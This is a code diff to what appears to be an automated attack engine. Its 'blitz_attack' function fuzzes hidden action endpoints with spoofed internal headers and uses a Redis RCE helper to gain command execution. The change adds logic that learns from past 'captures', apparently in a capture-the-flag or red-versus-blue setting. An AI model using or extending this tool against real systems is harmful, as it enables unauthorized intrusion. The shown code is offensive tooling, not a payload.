@@ -232,9 +232,19 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
                     exec_fn = lambda cmd: _redis_rce(target, svc["port"], cmd)
                 break
 
+    # Load learned strategies to prioritize what worked before
+    learned_priorities = {}
+    try:
+        from engine.strategy_evolution import StrategyEvolution
+        evo = StrategyEvolution()
+        learned_priorities = evo.get_priority_params()
+        if evo.captures:
+            _status(f"Loaded {len(evo.captures)} learned strategies", "95")
+    except Exception:
+        pass
+
     # FAST PATH: Concurrent hidden action fuzzing
     if not exec_fn:
-        # Prioritize api/app endpoints over generic cgi-bin
         all_go_eps = [ep for ep in (exploit_data.get("endpoints") or []) if "cgi-bin" in ep or "api" in ep]
         go_endpoints = sorted(all_go_eps, key=lambda e: (0 if "api" in e else 1))
         if go_endpoints:
@@ -271,7 +281,10 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
                     {"X-Internal": "true", "X-Debug": "true"},
                     None,
                 ]
-                for primary_param in ["fn", "func", "module", "action", "svc", "service"]:  # try all common param names
+                # Use learned priorities if available, otherwise defaults
+                learned_ap = learned_priorities.get("action_params", [])
+                primary_params = list(dict.fromkeys(learned_ap + ["fn", "func", "module", "action", "svc", "service"]))
+                for primary_param in primary_params:
                     if exec_fn:
                         break
                     for aw in action_words:
@@ -732,7 +745,15 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
                 new_sigs = defense.learn_from_capture(result)
                 if new_sigs:
                     _status(f"Blue team learned {len(new_sigs)} new defense signatures", "94")
-                    defense.generate_waf_rules()
+            except Exception:
+                pass
+
+            # Feed capture to strategy evolution — learn what works
+            try:
+                from engine.strategy_evolution import StrategyEvolution
+                evo = StrategyEvolution()
+                record = evo.record_capture(result)
+                _status(f"Strategy evolved: {len(evo.captures)} captures, avg {evo.strategies.get('avg_capture_time', 0):.0f}s", "95")
             except Exception:
                 pass
         else:
